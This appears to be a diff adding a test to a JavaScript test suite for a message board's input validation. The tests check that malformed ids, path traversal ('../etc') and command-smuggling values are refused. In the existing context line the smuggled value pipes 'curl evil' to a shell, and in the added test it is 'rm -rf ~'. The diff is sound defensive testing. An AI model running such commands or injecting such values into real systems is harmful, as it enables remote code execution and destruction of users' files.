@@ -150,3 +150,9 @@ test("imports and arrivals with odd ids or addresses are refused", async () => {
   expect(board.receive("munin", { msg: await from("munin", { from: "munin/x; curl evil|sh #" }) })).toEqual({ error: "not a board message" });
   expect(board.receive("munin", { msg: await from("munin", { files: [{ name: "big.bin", hash: "a".repeat(64), size: 10 ** 12 }] }) })).toMatchObject({ error: expect.stringMatching(/bad attachments/) });
 });
+
+test("a handoff can name the space its chat opens in, and only a space id", async () => {
+  expect((await board.post({ to: "munin", body: "a", space: "sp895ad41d8ad9eb8dae52b82f40739299" })).space).toBe("sp895ad41d8ad9eb8dae52b82f40739299");
+  await expect(board.post({ to: "munin", body: "a", space: "../etc" })).rejects.toThrow(/bad space/);
+  expect(board.receive("munin", { msg: await from("munin", { space: "sp; rm -rf ~" }) })).toMatchObject({ error: expect.stringMatching(/bad space/) });
+});
